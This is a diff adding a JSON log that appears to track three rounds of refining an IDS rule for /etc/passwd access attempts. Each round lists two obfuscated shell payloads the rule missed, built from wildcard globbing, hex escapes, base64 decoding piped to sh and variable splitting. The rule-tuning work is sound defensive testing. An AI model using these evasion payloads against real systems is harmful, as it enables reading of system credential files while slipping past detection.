@@ -1,0 +1,32 @@
+[
+    {
+        "iteration": 1,
+        "rule": "alert http any any -> any any (msg:\"ET WEB_SERVER Possible /etc/passwd Access Attempt\"; flow:to_server,established; content:\"/etc/passwd\"; nocase; http_uri; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/b?n/c?t /etc/p?sswd;$(printf \"\\x65\\x63\\x68\\x6f\\x20\\x24\\x48\\x4f\\x4d\\x45\")",
+            "echo 'L2Jpbj9jYXQgL2V0Yy9wYXNzd2Q=' | base64 -d && #$(a=who;b=ami;$a$b)"
+        ],
+        "timestamp": "2026-03-08T02:23:24.407219"
+    },
+    {
+        "iteration": 2,
+        "rule": "alert http any any -> any any (msg:\"ET WEB_SERVER Possible /etc/passwd Access Attempt\"; flow:to_server,established; content:\"/etc/passwd\"; nocase; http_uri; sid:1000001; rev:1;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/usr/bin/printf '%s\\n' $(/usr/bin/echo -n Y2F0IC9ldGMvcGFzc3dk | /usr/bin/base64 -d)",
+            "a=/b??/c?t; b=/e??/p??s??d; $a $b"
+        ],
+        "timestamp": "2026-03-08T02:24:03.101712"
+    },
+    {
+        "iteration": 3,
+        "rule": "alert http any any -> any any (msg:\"ET WEB_SERVER Possible /etc/passwd Access Attempt\"; flow:to_server,established; pcre:\"/\\/etc\\/passwd|%2Fetc%2Fpasswd|%2fetc%2fpasswd|Y2F0IC9ldGMvcGFzc3dk|Y2F0IC9ldGMvcGFzc3dE|Y2F0IC9FdGMvcGFzc3dk|Y2F0IC9FdGMvcGFzc3dE/i\"; sid:1000001; rev:2;)",
+        "missed_count": 2,
+        "missed_payloads": [
+            "/usr/bin/c$'\\x61't /etc/passwd",
+            "echo Y2F0IC9ldGMvcGFzc3dkCg== | base64 -d | sh"
+        ],
+        "timestamp": "2026-03-08T02:24:13.497680"
+    }
+]
